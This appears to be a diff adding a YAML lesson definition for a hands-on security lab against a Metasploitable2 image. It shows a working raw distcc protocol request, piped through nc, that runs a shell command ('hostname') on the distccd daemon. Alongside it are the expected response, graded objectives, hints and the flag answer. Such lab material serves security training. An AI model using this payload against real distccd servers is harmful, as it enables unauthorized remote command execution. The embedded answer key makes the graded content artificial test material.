@@ -1,0 +1,67 @@
+id: distcc-02-command-execution
+name: Distccd 02 · Command Execution Proof
+version: 1.0.0
+category: network-security
+difficulty: intermediate
+estimated_minutes: 30
+description: Send a distcc compile request that runs hostname and submit the returned hostname.
+environment:
+  provider: libvirt
+  target_image: redrabbit-metasploitable2
+learning_goals:
+- Understand how distccd executes remote compilation jobs.
+- Send a raw distcc request over the forwarded port.
+- Submit the hostname returned by the daemon.
+suggested_commands:
+- label: Run hostname through distccd
+  command: printf '%s\n' "DIST00000001ARGC00000008ARGV00000002shARGV00000002-cARGV00000012sh -c '(hostname)'ARGV00000001#ARGV00000002-cARGV00000006main.cARGV00000002-oARGV00000006main.oDOTI00000001A"
+    | nc -w 3 {host} {port_3632} | strings
+  description: Send a distcc job that runs hostname and print readable response strings.
+objectives:
+- id: identify-service
+  internal: true
+  title: Confirm the Distccd service
+  description: Verify that target TCP port 3632 is reachable on the target.
+  xp: 10
+  validation:
+    type: service_check
+    port: 3632
+- id: submit-answer
+  title: Submit the hostname returned by distccd
+  description: Run the distcc request command and submit the hostname shown after the SOUT length in the response.
+  xp: 45
+  validation:
+    type: flag_check
+    flag_sha256: 22bef5c708ce8e1ae01ecca265e0fb03cad34552685141e6cce1de22e57b2dec
+hints:
+- level: 1
+  objective_id: null
+  text: Run the printf | nc | strings command from the lesson against the forwarded distccd port.
+- level: 2
+  objective_id: null
+  text: Look for the DONE...SOUT... line; the hostname follows the length field.
+- level: 3
+  objective_id: null
+  text: 'Submit exactly: metasploitable'
+lessons:
+- id: command-execution
+  title: 01 · Execute a command through distccd
+  summary: Send a distcc compile job that runs hostname on the daemon host.
+  blocks:
+  - type: text
+    content: distccd accepts compiler jobs from remote clients. Because it does not restrict who may submit jobs, a crafted
+      request can run compiler wrapper commands on the server. Here the job runs hostname and returns the target name in the
+      SOUT field of the response.
+  - type: command
+    label: Run hostname via distccd
+    command: printf '%s\n' "DIST00000001ARGC00000008ARGV00000002shARGV00000002-cARGV00000012sh -c '(hostname)'ARGV00000001#ARGV00000002-cARGV00000006main.cARGV00000002-oARGV00000006main.oDOTI00000001A"
+      | nc -w 3 {host} {port_3632} | strings
+    description: Send the distcc request payload and print response strings.
+    expected_output: 'DONE00000001STAT00000000SERR00000000SOUT0000000fmetasploitable
+
+      DOTO00000000'
+    note: SOUT0000000f is followed by the command output metasploitable.
+  - type: callout
+    tone: info
+    title: Submit your answer
+    content: Submit the hostname exactly as metasploitable.
